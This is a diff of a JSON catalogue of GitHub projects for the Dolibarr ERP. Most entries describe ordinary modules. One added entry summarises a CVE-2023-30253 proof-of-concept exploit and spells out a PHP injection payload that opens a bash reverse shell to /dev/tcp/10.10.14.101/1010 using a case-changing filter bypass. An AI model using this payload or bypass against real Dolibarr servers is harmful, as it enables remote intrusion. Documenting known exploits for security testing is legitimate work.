-      "repoUrl": "https://github.com/Eoxia/doliwpshop",
-      "long1": "Module de connexion entre WPShop et Dolibarr. Maintained by Eoxia on GitHub, where it has earned 8 stars from the community.",
-      "long2": "It is actively developed, with work around dolibarr, dolibarr-module.",
-      "descriptionMd": "# Introduction\nWPShop is a WordPress plugin that turns a standard site into an e-commerce store synchronized natively with the Dolibarr ERP system. The plugin connects through the Dolibarr API, eliminating duplicate data entry and ensuring real-time updates for products, customers, orders, invoices, and quotes. Designed for French businesses, WPShop is free under the GPL V3 license and fully open source.\n\n# Key Features\n- **Native Dolibarr integration** – Syncs products, clients, orders, invoices, and quotes directly via API.  \n- **Zero duplication** – Eliminates manual imports or CSV exports; changes in either system reflect instantly.  \n- **French-focused e-commerce** – Built to comply with local regulations, including RGPD handling through the ERP.  \n- **Simple installation and configuration** – One-click plugin setup with intuitive settings for API credentials.  \n- **Open source and community driven** – Source code available on GitHub; contributions welcome under GPL V3.  \n- **Future compatibility plans** – Upcoming versions will support Odoo, while the current release focuses on Dolibarr.\n\n# Ecosystem and Community\nWPShop is distributed as a WordPress plugin and can be installed via the WordPress admin interface or by uploading the ZIP file. The full source repository hosts documentation, installation guides, and API usage examples. Users can access community support through the GitHub issues page and contact the Eoxia team for custom ERP integrations beyond Dolibarr.\n\n# Use Cases\n- **Small French retailers** looking to manage inventory and sales from a single WordPress front-end while keeping accounting in Dolibarr.  \n- **Businesses needing GDPR compliance** without handling legal aspects directly; the ERP manages data protection requirements.  \n- **Companies that want instant order processing**—orders placed on WordPress automatically create invoices or quotes in Dolibarr, reducing manual work and errors.",
+      "stars": 9,
+      "author": "bohdanpotuzhnyi",
+      "avatar": "https://avatars.githubusercontent.com/u/72936384?v=4",
+      "desc": "TalerBarr is a Dolibarr ERP & CRM module that syncs catalogues and orders with the GNU Taler payment ecosystem, adding a LibEuFin-based SEPA connector for bank integration.",
+      "demo": "https://talerbarr.potuzhnyi.com/",
+      "repoUrl": "https://github.com/bohdanpotuzhnyi/talerbarr",
+      "long1": "TalerBarr is a Dolibarr ERP & CRM module that bridges your catalogue with the GNU Taler payment ecosystem. Maintained by bohdanpotuzhnyi on GitHub, where it has earned 9 stars from the community.",
+      "long2": "Its topics on GitHub: dolibarr, erp, freesoftware.",
+      "descriptionMd": "# Introduction\nTalerBarr is a GNU Taler payment integration that synchronises order data between a merchant backend and the GNU Taler system. It provides a simple LibEuFin-based SEPA connector for bank account interactions, enabling merchants to accept Taler payments while keeping their financial records up to date. The module is designed for PHP 8.0+ environments and works with Dolibarr ERP & CRM version 22 or newer.\n\n# Key Features\n- **Taler payment support** – Accepts Taler transactions through a GNU Taler Merchant backend (v1.0.0+).  \n- **Data synchronization** – Automatically syncs order data after creation, after payment, and during refunds.  \n- **Payment reconciliation** – Daily re-check cron jobs keep the merchant’s records consistent with Taler settlements.  \n- **LibEuFin SEPA connector** – Provides a bank-account module that handles SEPA payments using the LibEuFin standard.  \n- **Easy installation** – Deploy via Dolibarr GUI (zip) or Git clone into the custom directory, then enable and configure from the module page.  \n- **Migration support** – New releases trigger automatic database schema migrations when the module is updated.  \n- **Open-source licensing** – Distributed under the GNU Affero General Public License v3.0 or later.\n\n# Ecosystem and Community\nTalerBarr includes comprehensive documentation hosted at docs.talerbarr.potuzhnyi.com, with tutorials available through tutorials.taler.net/merchant/talerbarr/index. The source code is maintained on GitHub (github.com/bohdanpotuzhnyi/talerbarr) and the LibEuFin connector is also open-source (github.com/bohdanpotuzhnyi/dolibarr-libeufinconnector). Issues, feature requests, and bug reports are managed via GitHub Issues. The project receives funding support from NLnet through the NGI Taler program.",
       "stack": [
         "PHP",
         "Dolibarr",
-        "Dolibarr Module"
+        "Erp",
+        "Freesoftware",
+        "Open Source"
       ],
-      "updated": "2 weeks ago",
-      "pushedAt": "2026-11-24T16:25:36+00:00",
-      "license": "GPL-3.0",
+      "updated": "8 months ago",
+      "pushedAt": "2026-04-30T11:13:40+00:00",
+      "license": "AGPL-3.0",
       "langs": [
         {
           "name": "PHP",
@@ -1100,40 +982,91 @@
           "size": 0
         },
         {
+          "name": "Shell",
+          "pct": 3,
+          "size": 0
+        },
+        {
           "name": "CSS",
-          "pct": 5,
+          "pct": 2,
           "size": 0
         }
       ],
       "versions": [
         {
-          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/23.0.1",
-          "name": "23.0.1"
+          "url": "https://github.com/bohdanpotuzhnyi/talerbarr/releases/tag/v0.3.2",
+          "name": "v0.3.2"
         },
         {
-          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/23.0.0",
-          "name": "23.0.0"
+          "url": "https://github.com/bohdanpotuzhnyi/talerbarr/releases/tag/v0.3.1",
+          "name": "v0.3.1"
         },
         {
-          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/1.2.0",
-          "name": "1.2.0"
+          "url": "https://github.com/bohdanpotuzhnyi/talerbarr/releases/tag/v0.3.0",
+          "name": "v0.3.0"
         },
         {
-          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/1.1.1",
-          "name": "1.1.1"
+          "url": "https://github.com/bohdanpotuzhnyi/talerbarr/releases/tag/v0.2.1",
+          "name": "v0.2.1"
         },
         {
-          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/1.1.0",
-          "name": "1.1.0"
+          "url": "https://github.com/bohdanpotuzhnyi/talerbarr/releases/tag/v0.2.0",
+          "name": "v0.2.0"
         }
       ],
       "topics": [
         "dolibarr",
-        "dolibarr-module"
+        "erp",
+        "freesoftware",
+        "open-source",
+        "payment",
+        "php",
+        "privacy",
+        "sync",
+        "taler"
       ],
-      "forks": 2,
-      "issues": 13,
-      "watchers": 4,
+      "issues": 1,
+      "addedAt": "2026-07-15T22:28:33.025070+00:00"
+    },
+    {
+      "slug": "dolibarr-17-0-0-exploit-cve-2023-30253",
+      "name": "Dolibarr-17.0.0-Exploit-CVE-2023-30253",
+      "fullName": "dollarboysushil/Dolibarr-17.0.0-Exploit-CVE-2023-30253",
+      "category": "Other",
+      "relation": "listed",
+      "stars": 9,
+      "author": "dollarboysushil",
+      "avatar": "https://avatars.githubusercontent.com/u/48991715?u=b5b4c1abf43a39c7d683416246da5d8d3c8f2a31&v=4",
+      "desc": "This Python script demonstrates how an authenticated user can exploit Dolibarr 17.0.0’s CMS Website plugin to inject PHP code by capitalizing the word “php”, bypassing filters and achieving remote command execution.",
+      "demo": null,
+      "repoUrl": "https://github.com/dollarboysushil/Dolibarr-17.0.0-Exploit-CVE-2023-30253",
+      "long1": "In Dolibarr 17.0.0 with the CMS Website plugin (core) enabled, an authenticated attacker can obtain remote command execution via php code injection bypassing the application restrictions. Maintained by dollarboysushil on GitHub, where it has earned 9 stars from the community.",
+      "long2": "Its topics on GitHub: cve-2023-30253, dolibarr, dolibarr-exploit.",
+      "descriptionMd": "# Introduction\nDolibarr-17.0.0-Exploit-CVE-2023-30253 is a proof-of-concept script that demonstrates how an authenticated user can achieve remote code execution in Dolibarr 17.0.0 when the CMS Website plugin is enabled. The exploit targets a case-sensitive filter bypass, allowing PHP code to be injected into website pages and executed on the server. It provides a step-by-step guide for creating a reverse shell using a simple Python helper script.\n\n# Key Features\n- **Case-sensitive filter bypass** – modifies the word “php” to “pHp” to evade input sanitization.\n- **Reverse shell generation** – injects `<?pHp exec(\"/bin/bash -c 'bash -i > /dev/tcp/10.10.14.101/1010 0>&1'\"); ?>` into a website page.\n- **Python automation script** – automates the injection process and opens a netcat listener for the reverse shell.\n- **Detailed screenshots** – visual walkthrough of each step from login to successful shell acquisition.\n- **Reference links** – includes official CVE advisory and Dolibarr repository URLs.\n\n# Use Cases\n- **Security testing** – validates the presence of CVE-2023-30253 in a Dolibarr 17.0.0 installation with CMS enabled.\n- **Educational demonstration** – shows how case manipulation can bypass PHP input filters in web applications.\n- **Reverse shell setup** – provides a ready-to-use payload for penetration testers needing an immediate command line on the target host.",
+      "stack": [
+        "Python",
+        "Cve 2023 30253",
+        "Dolibarr",
+        "Dolibarr Exploit"
+      ],
+      "updated": "2 years ago",
+      "pushedAt": "2024-06-24T16:39:06+00:00",
+      "license": "—",
+      "langs": [
+        {
+          "name": "Python",
+          "pct": 100,
+          "size": 0
+        }
+      ],
+      "versions": [],
+      "topics": [
+        "cve-2023-30253",
+        "dolibarr",
+        "dolibarr-exploit"
+      ],
+      "forks": 3,
+      "watchers": 1,
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
@@ -1156,7 +1089,7 @@
         "Dolibarr",
         "Verifactu"
       ],
-      "updated": "5 weeks ago",
+      "updated": "6 weeks ago",
       "pushedAt": "2026-11-03T11:54:08+00:00",
       "license": "GPL-3.0",
       "langs": [
@@ -1198,18 +1131,84 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
+      "slug": "doliwpshop",
+      "name": "doliwpshop",
+      "fullName": "Eoxia/doliwpshop",
+      "category": "E-commerce",
+      "relation": "listed",
+      "stars": 8,
+      "author": "Eoxia",
+      "avatar": "https://avatars.githubusercontent.com/u/3227847?v=4",
+      "desc": "WPShop is a free WordPress plugin that connects an e-commerce store to Dolibarr ERP, synchronizing products, customers, orders, invoices and quotes via a native API for seamless management.",
+      "demo": "https://www.wpshop.fr",
+      "repoUrl": "https://github.com/Eoxia/doliwpshop",
+      "long1": "Module de connexion entre WPShop et Dolibarr. Maintained by Eoxia on GitHub, where it has earned 8 stars from the community.",
+      "long2": "It is actively developed, with work around dolibarr, dolibarr-module.",
+      "descriptionMd": "# Introduction\nWPShop is a WordPress plugin that turns a standard site into an e-commerce store synchronized natively with the Dolibarr ERP system. The plugin connects through the Dolibarr API, eliminating duplicate data entry and ensuring real-time updates for products, customers, orders, invoices, and quotes. Designed for French businesses, WPShop is free under the GPL V3 license and fully open source.\n\n# Key Features\n- **Native Dolibarr integration** – Syncs products, clients, orders, invoices, and quotes directly via API.  \n- **Zero duplication** – Eliminates manual imports or CSV exports; changes in either system reflect instantly.  \n- **French-focused e-commerce** – Built to comply with local regulations, including RGPD handling through the ERP.  \n- **Simple installation and configuration** – One-click plugin setup with intuitive settings for API credentials.  \n- **Open source and community driven** – Source code available on GitHub; contributions welcome under GPL V3.  \n- **Future compatibility plans** – Upcoming versions will support Odoo, while the current release focuses on Dolibarr.\n\n# Ecosystem and Community\nWPShop is distributed as a WordPress plugin and can be installed via the WordPress admin interface or by uploading the ZIP file. The full source repository hosts documentation, installation guides, and API usage examples. Users can access community support through the GitHub issues page and contact the Eoxia team for custom ERP integrations beyond Dolibarr.\n\n# Use Cases\n- **Small French retailers** looking to manage inventory and sales from a single WordPress front-end while keeping accounting in Dolibarr.  \n- **Businesses needing GDPR compliance** without handling legal aspects directly; the ERP manages data protection requirements.  \n- **Companies that want instant order processing**—orders placed on WordPress automatically create invoices or quotes in Dolibarr, reducing manual work and errors.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Dolibarr Module"
+      ],
+      "updated": "1 week ago",
+      "pushedAt": "2026-12-08T16:44:15+00:00",
+      "license": "GPL-3.0",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 96,
+          "size": 0
+        },
+        {
+          "name": "CSS",
+          "pct": 4,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/23.0.1",
+          "name": "23.0.1"
+        },
+        {
+          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/23.0.0",
+          "name": "23.0.0"
+        },
+        {
+          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/1.2.0",
+          "name": "1.2.0"
+        },
+        {
+          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/1.1.1",
+          "name": "1.1.1"
+        },
+        {
+          "url": "https://github.com/Eoxia/doliwpshop/releases/tag/1.1.0",
+          "name": "1.1.0"
+        }
+      ],
+      "topics": [
+        "dolibarr",
+        "dolibarr-module"
+      ],
+      "forks": 5,
+      "issues": 13,
+      "watchers": 4,
+      "addedAt": "2026-07-15T22:28:33.025070+00:00"
+    },
+    {
       "slug": "reedcrm",
       "name": "reedcrm",
       "fullName": "Eoxia/reedcrm",
       "category": "Libraries",
       "relation": "listed",
-      "stars": 7,
+      "stars": 8,
       "author": "Eoxia",
       "avatar": "https://avatars.githubusercontent.com/u/3227847?v=4",
       "desc": "ReedCRM is a Dolibarr module that simplifies CRM functionality for users, providing an easy-to-use interface and streamlined customer management within the Dolibarr ERP/CRM platform.",
       "demo": null,
       "repoUrl": "https://github.com/Eoxia/reedcrm",
-      "long1": "simplification de la crm pour Dolibarr. Maintained by Eoxia on GitHub, where it has earned 7 stars from the community.",
+      "long1": "simplification de la crm pour Dolibarr. Maintained by Eoxia on GitHub, where it has earned 8 stars from the community.",
       "long2": "It is actively developed, with work around dolibarr, dolibarr-module.",
       "descriptionMd": "# Introduction\nReedCRM is a lightweight CRM module designed to simplify customer relationship management for users who need an easy-to-install solution. The module targets PHP environments running Dolibarr versions 23.0.0 through 24.0.0 and supports Windows, macOS, and Linux operating systems.\n\nThe project is released under the GPLv3 license and relies on the Saturne Framework (version 23.10.0) to provide a consistent backend structure. ReedCRM’s primary goal is to reduce the complexity of CRM tasks within an ERP context while maintaining compatibility with standard Dolibarr modules.\n\n# Key Features\n- **Simplified CRM workflow** – focuses on core customer management functions without unnecessary overhead.\n- **Cross-platform support** – works on Windows, macOS, and Linux servers.\n- **PHP 7.4.33 compatibility** – optimized for PHP environments that meet the minimum requirement.\n- **Dolibarr integration** – compatible with Dolibarr 23.x and 24.x releases; can be installed via the “Deploy/Install external module” menu or by cloning into the `dolibarr/htdocs/custom` directory.\n- **Saturne Framework dependency** – leverages Saturne (module ID 1906) for shared components and UI consistency.\n- **Dual-language interface** – available in French and English, with translation files included.\n\n# Ecosystem and Community\nReedCRM is distributed under the GPLv3 license, ensuring that users can freely modify and redistribute the module. Documentation is hosted on the official Dolibarr Wiki page for ReedCRM, providing installation instructions, configuration details, and troubleshooting tips. Support channels include the Dolibarr forum (https://dolibarr.fr) and direct email contact at technique@eoxia.com. The module’s source code is available on GitHub under the Eoxia organization, with a dedicated project board tracking open issues and feature requests.\n\n# Use Cases\nReedCRM serves organizations that require a straightforward CRM solution without extensive customization. Typical use cases include:\n- Small businesses integrating customer contact management into an existing Dolibarr ERP system.\n- Teams needing quick deployment of basic sales lead tracking within a PHP hosting environment.\n- Users who prefer a bilingual interface and want to avoid complex module configurations.\n\nThese scenarios benefit from ReedCRM’s focus on essential CRM functions, cross-platform operability, and compatibility with the latest Dolibarr releases.",
       "stack": [
@@ -1217,27 +1216,31 @@
         "Dolibarr",
         "Dolibarr Module"
       ],
-      "updated": "1 week ago",
-      "pushedAt": "2026-12-03T17:26:42+00:00",
+      "updated": "yesterday",
+      "pushedAt": "2026-12-15T16:00:52+00:00",
       "license": "GPL-3.0",
       "langs": [
         {
           "name": "PHP",
-          "pct": 80,
+          "pct": 78,
           "size": 0
         },
         {
           "name": "JavaScript",
-          "pct": 12,
+          "pct": 13,
           "size": 0
         },
         {
           "name": "SCSS",
-          "pct": 8,
+          "pct": 9,
           "size": 0
         }
       ],
       "versions": [
+        {
+          "url": "https://github.com/Eoxia/reedcrm/releases/tag/23.5.0",
+          "name": "23.5.0"
+        },
         {
           "url": "https://github.com/Eoxia/reedcrm/releases/tag/23.4.0",
           "name": "23.4.0"
@@ -1253,67 +1256,14 @@
         {
           "url": "https://github.com/Eoxia/reedcrm/releases/tag/23.3.0",
           "name": "23.3.0"
-        },
-        {
-          "url": "https://github.com/Eoxia/reedcrm/releases/tag/23.2.0",
-          "name": "23.2.0"
         }
       ],
       "topics": [
         "dolibarr",
         "dolibarr-module"
       ],
-      "forks": 13,
+      "forks": 16,
       "issues": 110,
-      "watchers": 3,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
-      "slug": "dolibarr-dbadmin",
-      "name": "Dolibarr_DbAdmin",
-      "fullName": "ksar-ksar/Dolibarr_DbAdmin",
-      "category": "DevTools",
-      "relation": "listed",
-      "stars": 7,
-      "author": "ksar-ksar",
-      "avatar": "https://avatars.githubusercontent.com/u/35605507?u=5b38ad4511f26df9ba5e57eec9298891625f555c&v=4",
-      "desc": "Dolibarr_DbAdmin is a PHP module that embeds Adminer to provide an integrated database management interface for Dolibarr ERP/CRM, allowing users to view, edit, export and manage the Dolibarr database directly from the application.",
-      "demo": null,
-      "repoUrl": "https://github.com/ksar-ksar/Dolibarr_DbAdmin",
-      "long1": "Dolibarr database administration tool based on Adminer. Maintained by ksar-ksar on GitHub, where it has earned 7 stars from the community.",
-      "long2": "Its topics on GitHub: dolibarr, adminer.",
-      "descriptionMd": "# Introduction\nDolibarr_DbAdmin is a PHP-based database administration tool that lets you view, edit, and export the database of an ERP/CRM system. It is built on Adminer, providing a lightweight web interface for managing tables, running queries, and handling data exports. The module is designed for administrators who need direct access to the underlying database while working within a familiar PHP environment.\n\n# Key Features\n- **Database management** – View table structures, edit rows, delete records, and run custom SQL queries through an intuitive web UI.  \n- **Export capabilities** – Export tables or entire databases in formats such as CSV, SQL, XML, or JSON with a single click.  \n- **Permission control** – Add new user permissions via the module’s permission screen to restrict access to specific database operations.  \n- **Multi-language support** – Adminer ships with 17 embedded languages; additional translations can be added by placing language files in the `langs` directory.  \n- **Easy deployment** – Install as a zip file through the system’s “Deploy external module” interface or clone the repository into the custom modules folder (`$dolibarr_main_document_root_alt/dbadmin`).  \n- **Open-source licensing** – Core code is released under GPLv3, while documentation is licensed under GFDL.\n\n# Ecosystem and Community\nDolibarr_DbAdmin integrates with the ERP/CRM platform through its module system. It relies on Adminer for database interactions and follows the same security model as the host application. The project includes a `COPYING` file for license details and a `README` that documents installation steps, language customization, and deployment options. Community interaction occurs via the repository’s issue tracker, where users can report bugs or request additional translations. The module is compatible with any PHP environment that supports Adminer, making it suitable for both Unix-based and Windows installations.",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Adminer"
-      ],
-      "updated": "5 years ago",
-      "pushedAt": "2021-10-12T07:26:03+00:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 100,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/ksar-ksar/Dolibarr_DbAdmin/releases/tag/1.1",
-          "name": "1.1"
-        },
-        {
-          "url": "https://github.com/ksar-ksar/Dolibarr_DbAdmin/releases/tag/1.0",
-          "name": "1.0"
-        }
-      ],
-      "topics": [
-        "dolibarr",
-        "adminer"
-      ],
-      "forks": 2,
-      "issues": 1,
       "watchers": 3,
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
@@ -1383,6 +1333,55 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
+      "slug": "dolibarr-dbadmin",
+      "name": "Dolibarr_DbAdmin",
+      "fullName": "ksar-ksar/Dolibarr_DbAdmin",
+      "category": "DevTools",
+      "relation": "listed",
+      "stars": 7,
+      "author": "ksar-ksar",
+      "avatar": "https://avatars.githubusercontent.com/u/35605507?u=5b38ad4511f26df9ba5e57eec9298891625f555c&v=4",
+      "desc": "Dolibarr_DbAdmin is a PHP module that embeds Adminer to provide an integrated database management interface for Dolibarr ERP/CRM, allowing users to view, edit, export and manage the Dolibarr database directly from the application.",
+      "demo": null,
+      "repoUrl": "https://github.com/ksar-ksar/Dolibarr_DbAdmin",
+      "long1": "Dolibarr database administration tool based on Adminer. Maintained by ksar-ksar on GitHub, where it has earned 7 stars from the community.",
+      "long2": "Its topics on GitHub: dolibarr, adminer.",
+      "descriptionMd": "# Introduction\nDolibarr_DbAdmin is a PHP-based database administration tool that lets you view, edit, and export the database of an ERP/CRM system. It is built on Adminer, providing a lightweight web interface for managing tables, running queries, and handling data exports. The module is designed for administrators who need direct access to the underlying database while working within a familiar PHP environment.\n\n# Key Features\n- **Database management** – View table structures, edit rows, delete records, and run custom SQL queries through an intuitive web UI.  \n- **Export capabilities** – Export tables or entire databases in formats such as CSV, SQL, XML, or JSON with a single click.  \n- **Permission control** – Add new user permissions via the module’s permission screen to restrict access to specific database operations.  \n- **Multi-language support** – Adminer ships with 17 embedded languages; additional translations can be added by placing language files in the `langs` directory.  \n- **Easy deployment** – Install as a zip file through the system’s “Deploy external module” interface or clone the repository into the custom modules folder (`$dolibarr_main_document_root_alt/dbadmin`).  \n- **Open-source licensing** – Core code is released under GPLv3, while documentation is licensed under GFDL.\n\n# Ecosystem and Community\nDolibarr_DbAdmin integrates with the ERP/CRM platform through its module system. It relies on Adminer for database interactions and follows the same security model as the host application. The project includes a `COPYING` file for license details and a `README` that documents installation steps, language customization, and deployment options. Community interaction occurs via the repository’s issue tracker, where users can report bugs or request additional translations. The module is compatible with any PHP environment that supports Adminer, making it suitable for both Unix-based and Windows installations.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Adminer"
+      ],
+      "updated": "5 years ago",
+      "pushedAt": "2021-10-12T07:26:03+00:00",
+      "license": "GPL-3.0",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 100,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/ksar-ksar/Dolibarr_DbAdmin/releases/tag/1.1",
+          "name": "1.1"
+        },
+        {
+          "url": "https://github.com/ksar-ksar/Dolibarr_DbAdmin/releases/tag/1.0",
+          "name": "1.0"
+        }
+      ],
+      "topics": [
+        "dolibarr",
+        "adminer"
+      ],
+      "forks": 2,
+      "issues": 1,
+      "watchers": 3,
+      "addedAt": "2026-07-15T22:28:33.025070+00:00"
+    },
+    {
       "slug": "mask4greece",
       "name": "mask4greece",
       "fullName": "TechnickSysAid/mask4greece",
@@ -1441,78 +1440,6 @@
       "forks": 4,
       "watchers": 4,
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
-      "slug": "saturne",
-      "name": "Saturne",
-      "fullName": "Evarisk/Saturne",
-      "category": "Libraries",
-      "relation": "listed",
-      "stars": 6,
-      "author": "Evarisk",
-      "avatar": "https://avatars.githubusercontent.com/u/18550414?v=4",
-      "desc": "Saturne is a PHP framework module for Dolibarr ERP/CRM that provides Evarisk’s library of objects and functions, enabling developers to extend Dolibarr with custom features across Windows, macOS, and Linux.",
-      "demo": null,
-      "repoUrl": "https://github.com/Evarisk/Saturne",
-      "long1": "FrameWork for Dolibarr. Maintained by Evarisk on GitHub, where it has earned 6 stars from the community.",
-      "long2": "It is actively developed, with work around dolibarr, dolibarr-erp, framework.",
-      "descriptionMd": "# Introduction\nSaturne is a PHP framework designed to extend Dolibarr ERP/CRM applications. It provides a library of objects and functions that help developers build custom modules for the Dolibarr platform. The framework targets users who need reusable code components within their Dolibarr installations, offering compatibility with Dolibarr 23.0.0 through 24.0.0 on Windows, macOS, and Linux environments.\n\n# Key Features\n- **Modular architecture**: Saturne supplies a set of PHP classes that can be integrated into new or existing Dolibarr modules.\n- **Cross-platform support**: Works on Windows, macOS, and Linux without modification.\n- **Easy installation**: Deploy via the Dolibarr “Deploy/Install external module” menu by uploading the ZIP archive, or clone directly into `dolibarr/htdocs/custom` with Git.\n- **Documentation and demos**: Official Wiki pages explain usage patterns; a live demo is available at demodoli.digirisk.com (demo/demo).\n- **Open-source licensing**: Released under GPLv3, allowing modification and redistribution.\n\n# Ecosystem and Community\nSaturne integrates directly into the Dolibarr ecosystem. It is listed as module number 436318 in the Dolibarr module registry and follows the Eldy Menu theme conventions. The project’s GitHub repository hosts an active issue tracker and a project board for open tasks. Community interaction occurs through the Dolibarr forum (dolibarr.fr) and via email support at technique@evarisk.com. Documentation is maintained on the official Wiki, providing step-by-step guides for installation and development. The framework supports both French and English translations, ensuring accessibility for a broad user base.",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Dolibarr Erp",
-        "Framework",
-        "Dolibarr Module"
-      ],
-      "updated": "1 week ago",
-      "pushedAt": "2026-12-03T17:23:48+00:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 75,
-          "size": 0
-        },
-        {
-          "name": "JavaScript",
-          "pct": 16,
-          "size": 0
-        },
-        {
-          "name": "SCSS",
-          "pct": 9,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.12.0",
-          "name": "23.12.0"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.11.0",
-          "name": "23.11.0"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.10.1",
-          "name": "23.10.1"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.10.0",
-          "name": "23.10.0"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.9.2",
-          "name": "23.9.2"
-        }
-      ],
-      "topics": [
-        "dolibarr",
-        "dolibarr-erp",
-        "framework",
-        "dolibarr-module"
-      ],
-      "addedAt": "2026-09-12T02:22:13.559910+00:00"
     },
     {
       "slug": "dolibarr-debugbar-module",
@@ -1633,6 +1560,220 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
+      "slug": "saturne",
+      "name": "Saturne",
+      "fullName": "Evarisk/Saturne",
+      "category": "Libraries",
+      "relation": "listed",
+      "stars": 6,
+      "author": "Evarisk",
+      "avatar": "https://avatars.githubusercontent.com/u/18550414?v=4",
+      "desc": "Saturne is a PHP framework module for Dolibarr ERP/CRM that provides Evarisk’s library of objects and functions, enabling developers to extend Dolibarr with custom features across Windows, macOS, and Linux.",
+      "demo": null,
+      "repoUrl": "https://github.com/Evarisk/Saturne",
+      "long1": "FrameWork for Dolibarr. Maintained by Evarisk on GitHub, where it has earned 6 stars from the community.",
+      "long2": "It is actively developed, with work around dolibarr, dolibarr-erp, framework.",
+      "descriptionMd": "# Introduction\nSaturne is a PHP framework designed to extend Dolibarr ERP/CRM applications. It provides a library of objects and functions that help developers build custom modules for the Dolibarr platform. The framework targets users who need reusable code components within their Dolibarr installations, offering compatibility with Dolibarr 23.0.0 through 24.0.0 on Windows, macOS, and Linux environments.\n\n# Key Features\n- **Modular architecture**: Saturne supplies a set of PHP classes that can be integrated into new or existing Dolibarr modules.\n- **Cross-platform support**: Works on Windows, macOS, and Linux without modification.\n- **Easy installation**: Deploy via the Dolibarr “Deploy/Install external module” menu by uploading the ZIP archive, or clone directly into `dolibarr/htdocs/custom` with Git.\n- **Documentation and demos**: Official Wiki pages explain usage patterns; a live demo is available at demodoli.digirisk.com (demo/demo).\n- **Open-source licensing**: Released under GPLv3, allowing modification and redistribution.\n\n# Ecosystem and Community\nSaturne integrates directly into the Dolibarr ecosystem. It is listed as module number 436318 in the Dolibarr module registry and follows the Eldy Menu theme conventions. The project’s GitHub repository hosts an active issue tracker and a project board for open tasks. Community interaction occurs through the Dolibarr forum (dolibarr.fr) and via email support at technique@evarisk.com. Documentation is maintained on the official Wiki, providing step-by-step guides for installation and development. The framework supports both French and English translations, ensuring accessibility for a broad user base.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Dolibarr Erp",
+        "Framework",
+        "Dolibarr Module"
+      ],
+      "updated": "yesterday",
+      "pushedAt": "2026-12-15T16:12:20+00:00",
+      "license": "GPL-3.0",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 73,
+          "size": 0
+        },
+        {
+          "name": "JavaScript",
+          "pct": 18,
+          "size": 0
+        },
+        {
+          "name": "SCSS",
+          "pct": 9,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.16.0",
+          "name": "23.16.0"
+        },
+        {
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.15.0",
+          "name": "23.15.0"
+        },
+        {
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.14.0",
+          "name": "23.14.0"
+        },
+        {
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.13.0",
+          "name": "23.13.0"
+        },
+        {
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.12.0",
+          "name": "23.12.0"
+        }
+      ],
+      "topics": [
+        "dolibarr",
+        "dolibarr-erp",
+        "framework",
+        "dolibarr-module"
+      ],
+      "forks": 34,
+      "addedAt": "2026-09-12T02:22:13.559910+00:00"
+    },
+    {
+      "slug": "dolibarr-module-subventions",
+      "name": "dolibarr_module_subventions",
+      "fullName": "disQutons/dolibarr_module_subventions",
+      "category": "Libraries",
+      "relation": "listed",
+      "stars": 5,
+      "author": "disQutons",
+      "avatar": "https://avatars.githubusercontent.com/u/182219140?v=4",
+      "desc": "Dolibarr module for tracking grants, funding sources, and payment flows within the ERP system. It integrates with Dolibarr’s core modules, allowing users to record grant agreements, monitor disbursements, and generate payment reports.",
+      "demo": "https://www.disqutons.fr/",
+      "repoUrl": "https://github.com/disQutons/dolibarr_module_subventions",
+      "long1": "Module Dolibarr pour le suivi des subventions, financements et paiements. Maintained by disQutons on GitHub, where it has earned 5 stars from the community.",
+      "long2": "It is actively developed, with work around dolibarr, financement, module-builder.",
+      "descriptionMd": "# Introduction\ndolibarr_module_subventions is a module designed to manage public subsidies and financial aid within an ERP/CRM environment. It provides tools for recording subsidy applications, tracking approval status, and generating reports on funding received. The module targets organizations that receive or distribute government grants, educational institutions, NGOs, or any entity that needs to maintain detailed records of financial assistance.\n\nThe core purpose of dolibarr_module_subventions is to streamline the administration of subsidies by offering a structured workflow for application submission, validation, and disbursement tracking. Users can create custom subsidy types, attach supporting documents, and set approval rules that match their internal policies or external regulatory requirements. The module also supports integration with payment gateways so that approved funds can be transferred directly through the system.\n\n# Key Features\n- **Subsidy Lifecycle Management** – Create, edit, and archive subsidy records with fields for applicant details, funding amounts, and eligibility criteria.\n- **Approval Workflow** – Define multi-step approval chains; notifications are sent to designated reviewers when a new application is submitted or when status changes occur.\n- 